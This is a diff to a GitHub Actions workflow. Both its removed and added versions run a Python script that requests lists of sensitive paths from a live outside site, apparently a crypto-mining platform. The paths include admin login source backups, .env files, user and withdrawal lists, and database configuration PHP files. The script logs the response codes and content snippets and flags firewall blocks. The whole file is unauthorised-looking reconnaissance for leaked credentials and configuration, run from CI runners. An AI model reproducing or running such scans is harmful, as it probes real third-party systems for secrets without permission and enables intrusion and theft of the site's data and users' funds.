@@ -4,20 +4,14 @@ on:
 jobs:
   quick:
     runs-on: ubuntu-latest
-    strategy:
-      max-parallel: 20
-      matrix:
-        idx: [0,1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19]
     steps:
-      - name: txtback
-        env:
-          IDX: ${{ matrix.idx }}
+      - name: cfg
         run: |
           python3 - <<'PY'
-          import os,requests
-          B='https://mining.aipopo.click'; ps=['/admin/login.txt','/admin/login_source.txt','/admin/login.php.src','/admin/login.php.source','/admin/login.php.disabled','/admin/login.bak.txt','/admin/login_old.txt','/admin/login.backup.txt','/admin/config.txt','/admin/config.php.txt','/admin/db.txt','/admin/settings.txt','/admin/users.txt','/admin/withdrawals.txt','/admin/.env.txt','/admin/env.txt','/admin/config.json','/admin/login.json','/admin/login.bak','/admin/index.txt']
-          p=ps[int(os.environ['IDX'])]
-          try:
-            r=requests.get(B+p,timeout=15); print('TXT',os.environ['IDX'],p,r.status_code,len(r.content),'SPA' if 'CryptoMine' in r.text else ('WAF' if '网站防火墙' in r.text else r.text[:160].replace('\n',' ')),flush=True)
-          except Exception as e: print('TXT',os.environ['IDX'],p,'ERR',str(e)[:80],flush=True)
+          import requests
+          B='https://mining.aipopo.click'; ps=['/config.php','/db.php','/database.php','/backend/config.php','/backend/db.php','/backend/database.php','/backend/functions.php','/backend/init.php','/backend/bootstrap.php','/backend/auth.php','/backend/session.php','/config/config.php','/config/database.php','/config/db.php','/includes/config.php','/includes/db.php','/common/config.php','/app/config.php','/admin.php','/backend/index.php']
+          for p in ps:
+            try:
+              r=requests.get(B+p,timeout=10); print('CFG',p,r.status_code,len(r.content),'SPA' if 'CryptoMine' in r.text else repr(r.text[:140]),flush=True)
+            except Exception as e: print('CFG',p,'ERR',str(e)[:80],flush=True)
           PY
